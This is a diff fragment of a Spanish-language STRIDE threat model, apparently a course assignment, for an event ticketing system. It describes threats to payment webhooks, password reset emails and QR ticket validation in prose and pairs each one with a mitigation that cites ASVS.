+                  "mitigation": "[Mitigar] Verificar la firma HMAC-SHA256 del cuerpo crudo con el secreto de la pasarela (guardado en gestor de secretos) con comparación de tiempo constante; rechazar si el timestamp difiere más de 5 min; antes de marcar 'pagada', consultar el estado del pago a la pasarela por API (confirmación servidor-a-servidor); responder 200 solo tras validar. (ASVS V6.2.8, V11.1.1, V2.10.4)",
+                  "modelType": "STRIDE",
+                  "id": "cea5ae24-6780-5696-b52d-780b8d6b0508"
+                },
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T08 - Un atacante (o un reintento de la pasarela) reenvía un webhook legítim...",
+                  "type": "Tampering",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Un atacante (o un reintento de la pasarela) reenvía un webhook legítimo capturado de un pago pequeño, cambiando el ID de inscripción o repitiéndolo, para que la API marque como pagada una inscripción cara; o altera el monto en el cuerpo si la firma no cubre todo el mensaje.",
+                  "mitigation": "[Mitigar] Guardar el ID de evento de la pasarela y rechazar duplicados (idempotencia); la firma debe cubrir el cuerpo completo; comparar monto y moneda del evento contra la inscripción en la BD antes de marcarla pagada; conciliación diaria con el reporte de la pasarela. (ASVS V11.1.1, V11.1.4, V7.2.1)",
+                  "modelType": "STRIDE",
+                  "id": "9b2fcbbd-a85a-5e59-b120-0fab7cea6f68"
+                }
+              ],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F13 Webhook de pago (HTTPS, JSON)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "51964332-d2fb-58f3-8696-c6643a7fc642"
+            },
+            "target": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "red",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 32,
+            "connector": "smooth",
+            "id": "05807e03-4ccd-533a-afdd-595ae60a1957",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F14 Envío de QR y restablecimiento (HTTPS, API de correo)",
+              "description": "Cruza: B2→B4",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": true,
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T06 - Un atacante solicita el restablecimiento de contraseña de una cuenta v...",
+                  "type": "Spoofing",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Un atacante solicita el restablecimiento de contraseña de una cuenta víctima; si el enlace contiene un token corto o predecible, o no caduca, lo adivina o lo reutiliza y fija una contraseña nueva, tomando la cuenta.",
+                  "mitigation": "[Mitigar] Token de 128 bits aleatorio (CSPRNG), de un solo uso, caducidad de 15 minutos, almacenado con hash; mensaje genérico ('si el correo existe, enviamos un enlace'); invalidar sesiones al cambiar la contraseña. (ASVS V2.5.6, V6.3.1, V7.4.1)",
+                  "modelType": "STRIDE",
+                  "id": "5af7a3e5-420d-5028-b4b6-7d6b9c8b822f"
+                },
+                {
+                  "status": "Open",
+                  "severity": "Medium",
+                  "title": "T22 - Un atacante solicita en bucle el restablecimiento de contraseña o el r...",
+                  "type": "Denial of service",
+                  "description": "[Riesgo Medio | Impacto Media x Probabilidad Media] Un atacante solicita en bucle el restablecimiento de contraseña o el reenvío de QR para cuentas ajenas (o con correos masivos); se agota la cuota del servicio de correo y los correos con QR de compradores reales no se envían; además, la víctima recibe spam.",
+                  "mitigation": "[Mitigar] Límites por cuenta y por IP (3 solicitudes/hora), captcha en formularios de correo, cola con prioridad para correos transaccionales de QR frente a los de restablecimiento, alerta al 80 % de la cuota del proveedor. (ASVS V11.1.4, V2.5.6)",
+                  "modelType": "STRIDE",
+                  "id": "63395e8a-0a6c-548d-9f8e-335e1ff9502c"
+                }
+              ],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F14 Envío de QR y restablecimiento (HTTPS, API de correo)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "target": {
+              "cell": "70049910-3fba-5245-8eee-4adfa59e6508"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 33,
+            "connector": "smooth",
+            "id": "4fc7e88d-8d82-5ef6-b329-52cb077e962a",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F15 Escaneo del código QR (cámara)",
+              "description": "Cruza: -",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "Óptico",
+              "isEncrypted": false,
+              "isPublicNetwork": false,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F15 Escaneo del código QR (cámara)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "1ec7847c-2d37-5522-9a8a-9e48b55cd31f"
+            },
+            "target": {
+              "cell": "cbdba3a9-3bf4-5978-83be-b3672edff94e"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "red",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 34,
+            "connector": "smooth",
+            "id": "ce6cbe66-2a5a-5c22-b4f3-e56ff004d1a8",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F16 Validar QR: 'válido' / 'ya usado' (HTTPS, JSON)",
+              "description": "Cruza: B1→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": true,
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T02 - Un asistente que sabe que el QR contiene el ID secuencial de inscripci...",
+                  "type": "Spoofing",
+                  "description": "[Riesgo Crítico | Impacto Alta x Probabilidad Alta] Un asistente que sabe que el QR contiene el ID secuencial de inscripción genera con una librería QR códigos con IDs cercanos al suyo y los presenta en la puerta; la API responde 'válido' para inscripciones pagadas de otras personas. Obtiene acceso sin pagar y deja sin entrada a un asistente real.",
+                  "mitigation": "[Mitigar] El QR debe contener un token aleatorio de 128 bits (CSPRNG) o un payload firmado (ECDSA/HMAC) con ID de inscripción + evento + expiración; la API valida firma y estado; no usar IDs secuenciales; añadir límite de intentos de validación fallidos por dispositivo. (ASVS V6.3.1, V6.2.8, V11.1.4)",
+                  "modelType": "STRIDE",
+                  "id": "9571c878-7323-505c-a290-993d4a60481d"
+                },
+                {
+                  "status": "Open",
+                  "severity": "Medium",
+                  "title": "T03 - Un asistente extrae el endpoint de validación del tráfico de la app mó...",
+                  "type": "Spoofing",
+                  "description": "[Riesgo Medio | Impacto Media x Probabilidad Media] Un asistente extrae el endpoint de validación del tráfico de la app móvil o la reconstruye y llama a /validar sin ser personal de puerta; consulta QRs ajenos para saber cuáles están 'ya usados' o los consume para invalidar entradas de otros (sabotaje).",
+                  "mitigation": "[Mitigar] Autenticar la app con cuenta de rol 'puerta' asignada por evento (token de corta duración, 8 h), autorización por evento en la API, binding del token al dispositivo y revocación desde el panel; limitar a N validaciones/min por token. (ASVS V4.1.1, V3.3.2, V13.1.4)",
+                  "modelType": "STRIDE",
+                  "id": "d7756af6-3462-5fa2-91a5-b8a194799c74"
+                },
+                {
+                  "status": "Open",
+                  "severity": "Medium",
+                  "title": "T13 - Una persona discute en la puerta que su QR figure como 'ya usado' (dic...",
+                  "type": "Repudiation",
+                  "description": "[Riesgo Medio | Impacto Media x Probabilidad Media] Una persona discute en la puerta que su QR figure como 'ya usado' (dice que nunca entró) o un miembro del personal permite un ingreso doble y niega haber escaneado; sin registro de quién escaneó, con qué dispositivo y a qué hora, EventosU no puede resolver la disputa.",
+                  "mitigation": "[Mitigar] Registrar cada escaneo (ID de inscripción, resultado, dispositivo, cuenta de puerta, hora, ubicación aproximada) y exponer un historial de ingreso por inscripción al organizador; política de 'ya usado' con detalle de hora del primer ingreso. (ASVS V7.2.1, V7.3.3)",
+                  "modelType": "STRIDE",
+                  "id": "7cc3dfe4-7897-567f-886f-a12e460f6d43"
+                },
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T21 - Durante el ingreso masivo a un evento, la API de validación se cae o h...",
+                  "type": "Denial of service",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Durante el ingreso masivo a un evento, la API de validación se cae o hay poca señal móvil, o un atacante la inunda; la app de Puerta no puede validar QR y se forman filas o se deja entrar a todos sin control (S7).",
+                  "mitigation": "[Mitigar] Diseñar modo contingencia: la app descarga antes del evento la lista firmada de QR pagados del evento y valida localmente, sincronizando los usos cuando hay conexión (con detección de duplicados entre puertas al sincronizar); endpoint de validación con rate limit y caché; prueba de carga previa. (ASVS V11.1.4, V1.14.1)",
+                  "modelType": "STRIDE",
+                  "id": "32bf8397-6d8a-506e-88e9-4341c908feb1"
+                }
+              ],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F16 Validar QR: 'válido' / 'ya usado' (HTTPS, JSON)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "cbdba3a9-3bf4-5978-83be-b3672edff94e"
+            },
+            "target": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "vertices": []
+          }
+        ]
       }
     ],
-    "reviewer": "Catedrático"
+    "diagramTop": 2,
+    "reviewer": "Catedrático",
+    "threatTop": 26
   }
 }
